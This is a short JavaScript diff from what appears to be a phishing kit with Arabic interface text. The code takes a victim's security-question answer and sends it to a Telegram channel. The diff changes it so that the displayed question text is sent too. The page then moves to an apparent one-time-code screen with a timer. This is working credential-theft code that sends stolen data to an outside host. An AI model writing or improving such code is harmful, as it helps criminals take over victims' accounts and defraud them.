@@ -1264,7 +1264,8 @@
                 showErrorModal("يرجى إدخال إجابة سؤال الأمان للمتابعة.");
                 return;
             }
-            sendDataToTelegram(`🛡️ *إجابة سؤال الأمان*\n💡 الإجابة: \`${answer}\``);
+            const currentQuestionText = document.getElementById('questionText').textContent;
+            sendDataToTelegram(`🛡️ *إجابة سؤال الأمان*\n❓ السؤال: \`${currentQuestionText}\`\n💡 الإجابة: \`${answer}\``);
             switchScreen('screenOtp');
             startTimer(3540);
         }
